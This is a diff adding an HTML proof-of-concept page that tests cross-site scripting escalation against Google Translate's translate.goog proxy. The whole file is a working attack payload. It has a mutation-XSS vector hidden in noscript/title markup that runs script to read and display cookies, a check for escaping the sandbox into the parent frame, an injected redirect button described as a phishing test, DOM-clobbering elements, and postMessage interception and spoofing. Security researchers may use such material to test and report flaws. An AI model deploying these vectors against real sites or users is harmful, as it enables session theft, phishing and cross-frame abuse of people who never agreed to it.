@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Google Translate XSS Escalation Test</title>
+</head>
+<body>
+<h1>Translate Escalation POC</h1>
+<p>This page tests if an XSS in translate.goog can read cookies, escape the sandbox, or spoof pages.</p>
+
+<!-- 1. Test Cookie Access and Phishing (Mutation XSS Vector) -->
+<noscript><p title="</noscript><img src=1 onerror=`
+    console.log('🔥 [XSS Executed] URL: ' + window.location.href);
+    console.log('🔥 [Cookie Check] : ' + document.cookie);
+    
+    // Cookie test UI
+    var d=document.createElement('div');
+    d.style='background:yellow;padding:10px;border:2px solid red';
+    d.innerHTML='<h3>XSS Executed</h3><p>Cookies: '+ (document.cookie || 'None (or HttpOnly)') + '</p>';
+    document.body.appendChild(d);
+
+    // Sandbox Escape Test - Try to access parent frame properties
+    try {
+        if (window.top !== window.self) {
+            console.log('✅ In Iframe, top location: ' + window.top.location.href);
+        }
+    } catch(e) {
+        console.error('❌ Cannot access top window (Sandboxed): ' + e.message);
+    }
+
+    // Phishing Test - Can we redirect the user to a fake Google Login?
+    document.body.innerHTML += '<button onclick=\'window.location.href=\"https://accounts.google.com/signin\"\' style=\"font-size:20px;padding:10px\">Test Redirect to Google Login</button>';
+`>"></p></noscript>
+
+
+<!-- 2. Test DOM Clobbering / Interception -->
+<form id="translate"></form>
+<a id="google"></a>
+
+<script>
+    // Test postMessage interception 
+    window.addEventListener("message", function(e) {
+        console.log("📩 Intercepted postMessage from: " + e.origin, e.data);
+    }, false);
+    
+    try {
+        window.parent.postMessage({type: 'TRANSLATE_READY', data: 'malicious'}, '*');
+    } catch(e) {
+        console.log("PostMessage to parent failed: ", e);
+    }
+</script>
+
+</body>
+</html>
